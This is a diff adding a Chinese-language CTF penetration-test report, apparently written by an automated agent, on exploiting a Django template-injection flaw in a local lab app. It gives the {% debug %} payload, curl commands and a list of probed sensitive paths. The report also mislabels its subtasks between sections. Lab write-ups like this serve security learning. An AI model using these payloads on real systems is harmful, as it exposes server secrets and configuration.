@@ -1,0 +1,174 @@
+# Web 渗透测试执行报告
+
+## 1. 任务概述
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:32779/ |
+| 任务类型 | CTF Web 挑战解题 |
+| 题目提示 | Can you find the hidden flag? Hint: Check the context |
+| 执行时间 | 2026-12-03 14:30:00 - 14:44:47 |
+| 执行结果 | 成功获取 flag |
+
+## 2. Flag 结果
+
+```
+flag{fa1d018a-9a02-4ccb-a2d4-98ec79c62603}
+```
+
+## 3. 执行计划与子任务分解
+
+采用递归式任务树，将整体目标分解为三个串行子任务：
+
+| 编号 | 子任务名称 | 状态 | 工具调用次数 |
+|------|-----------|------|-------------|
+| 1-1 | HTTP请求格式修正获取正常响应 | 已完成 | 6 (全部成功) |
+| 1-2 | SSTI模板注入探测与利用 | 已完成 | 4 (全部成功) |
+| 1-3 | Flag证据整理与最终输出 | 已完成 | 1 (全部成功) |
+
+## 4. 子任务执行详情
+
+### 4.1 子任务 1-1: HTTP请求格式修正获取正常响应
+
+**问题**: 初始访问目标返回 HTTP 400 Bad Request，无法正常获取页面内容。
+
+**排查过程**:
+
+1. 使用 `do_http_request` 发送包含完整标准请求头的 GET 请求，Host 设置为 `127.0.0.1:32779`，仍返回 400。
+2. 响应体为 Django 调试页面，异常类型为 `DisallowedHost`，错误信息: `Invalid HTTP_HOST header: '127.0.0.1:32779'. You may need to add '127.0.0.1' to ALLOWED_HOSTS.`
+3. 确认目标为 Django 3.2 应用 (WSGIServer/0.2 CPython/3.9.25)。
+4. 尝试 `send_http_request_packet` 设置 `Host: 127.0.0.1`（不带端口），工具将 Host 头解析为连接目标，导致连接端口 80 失败。
+5. 尝试 `curl -H "Host: 127.0.0.1"` 返回 502 Bad Gateway，发现环境存在 HTTP 代理。
+6. 最终方案: `curl -s --noproxy '*' -H 'Host: localhost' http://127.0.0.1:32779/` 返回 HTTP 200。
+
+**成功请求方式**:
+
+```bash
+curl -s --noproxy '*' -H 'Host: localhost' http://127.0.0.1:32779/
+```
+
+**获取的页面内容**:
+
+```html
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SSTI Demo</title>
+</head>
+<body>
+    <h1>SSTI Demo</h1>
+    <form action="/greet/" method="get">
+        <label for="name">Enter your name:</label>
+        <input type="text" id="name" name="name">
+        <button type="submit">Greet</button>
+    </form>
+</body>
+</html>
+```
+
+**路径探测结果**:
+
+| 路径 | 状态码 | 说明 |
+|------|--------|------|
+| / | 200 | SSTI Demo 首页 |
+| /?flag | 200 | 与首页相同，无额外内容 |
+| /index.html | 404 | 不存在 |
+| /index | 404 | 不存在 |
+| /flag | 404 | 不存在 |
+| /hint | 404 | 不存在 |
+
+**关键发现**: 页面标题为 "SSTI Demo"，包含一个向 `/greet/` 端点提交 `name` GET 参数的表单，明确指向服务端模板注入攻击面。
+
+### 4.2 子任务 1-2: SSTI模板注入探测与利用
+
+**探测步骤**:
+
+1. **基础数学运算测试**: 发送 `{{7*7}}` (URL编码: `%7B%7B7*7%7D%7D`)，返回 `TemplateSyntaxError`，确认存在模板注入且引擎为 Django Template（Jinja2 会返回计算结果 49）。
+
+2. **引擎类型确认**: 发送 `{{config}}` (Jinja2 特征 payload)，返回 `Hello, ` (空渲染)，进一步确认非 Jinja2 引擎。
+
+3. **Django debug 标签利用**: 发送 `{% debug %}` (URL编码: `%7B%25+debug+%25%7D`)，返回 183KB 完整模板上下文数据。
+
+4. **flag 提取**: 在 debug 输出中 grep 搜索 flag 关键字，发现:
+   - 源码证据: `flag = open('/flag.txt').read()`
+   - 上下文变量: `'FLAG': flag`
+   - 实际值: `'FLAG': 'flag{fa1d018a-9a02-4ccb-a2d4-98ec79c62603}'`
+
+5. **验证确认**: 使用 `grep -oP "flag\{[^}]+\}"` 从 debug 响应中精确提取 flag 值，输出唯一结果。
+
+**利用命令**:
+
+```bash
+curl -s --noproxy '*' -H 'Host: localhost' \
+  'http://127.0.0.1:32779/greet/?name=%7B%25+debug+%25%7D' \
+  2>/dev/null | grep -oP "flag\{[^}]+\}"
+```
+
+**响应关键片段**:
+
+```
+flag{fa1d018a-9a02-4ccb-a2d4-98ec79c62603}
+```
+
+### 4.3 子任务 1-3: 隐藏路径与源码泄露枚举
+
+**探测清单与结果**:
+
+| 路径 | 状态码 | 响应大小 | 结论 |
+|------|--------|----------|------|
+| /robots.txt | 404 | 2196B | 不存在 |
+| /sitemap.xml | 404 | 2199B | 不存在 |
+| /.git/HEAD | 404 | 2193B | 无 Git 泄露 |
+| /.git/config | 404 | 2199B | 无 Git 泄露 |
+| /source | 404 | 2184B | 不存在 |
+| /flag | 404 | 2178B | 不存在 |
+| /debug | 404 | 2181B | 不存在 |
+| /config | 404 | 2184B | 不存在 |
+| /backup.zip | 404 | 2196B | 不存在 |
+| /.env | 404 | 2178B | 不存在 |
+| /api/flag | 404 | 2190B | 不存在 |
+
+**结论**: 所有常见隐藏路径均返回 404，排除直接路径访问获取 flag 的可能性。
+
+## 5. 漏洞分析
+
+### 5.1 Django 模板 SSTI 注入
+
+| 属性 | 值 |
+|------|-----|
+| 漏洞类型 | Server-Side Template Injection (CWE-1336) |
+| 严重程度 | 高危 |
+| 影响端点 | /greet/?name= |
+| 触发参数 | name (GET) |
+| 漏洞根因 | 用户输入被直接作为 Django Template 字符串编译渲染 |
+| 信息泄露范围 | 完整模板上下文、所有 imported modules、settings 配置 |
+| 已上报 | 通过 cybersecurity-risk 工具落库 |
+
+### 5.2 附加信息泄露
+
+- Django 调试模式开启（生产环境应关闭 DEBUG=True）
+- ALLOWED_HOSTS 配置不完整（仅含 localhost，缺少 127.0.0.1）
+- 完整 Python 模块路径通过 debug 标签暴露
+
+## 6. 获取方法总结
+
+1. 目标应用为 Django 3.2 SSTI Demo，`ALLOWED_HOSTS` 仅配置 `localhost`，使用 IP 地址访问触发 400 DisallowedHost。
+2. 修正 Host 头为 `localhost` 并绕过环境代理后获取 200 正常响应。
+3. 首页暴露 `/greet/?name=` 端点，用户输入直接作为 Django 模板字符串渲染，构成 SSTI 注入点。
+4. 使用 Django 内置 `{% debug %}` 标签回显完整模板上下文，view 层代码将 `/flag.txt` 文件内容注入 context 字典的 `FLAG` 键，直接从回显中提取 flag。
+
+## 7. 证据文件索引
+
+| 文件 | 说明 |
+|------|------|
+| task_1-1_http_request_fix/tool_calls/ | 子任务1-1全部HTTP请求记录 |
+| task_1-2_ssti模板注入探测与利用/tool_calls/ | SSTI探测与利用完整记录 |
+| task_1-2_ssti模板注入探测与利用/tool_calls/2_bash_ssti_probe_urlencoded.md | 183KB debug完整输出 |
+| task_1-3_flag证据整理与最终输出/tool_calls/1_cybersecurity-risk.md | 漏洞上报记录 |
+| task_1-4_hidden_path_enum/tool_calls/1_bash_batch_probe_hidden_paths.md | 隐藏路径枚举结果 |
+
+## 8. 结论
+
+本次渗透测试在约 15 分钟内完成。核心发现为 Django 模板 SSTI 注入漏洞，通过 `{% debug %}` 标签直接读取模板上下文变量获取 flag。隐藏路径枚举与外部链接（dpaste.com）方向均无有效线索，最终确认 flag 通过模板注入途径获取。所有证据链完整可复现，漏洞已通过 cybersecurity-risk 工具落库。
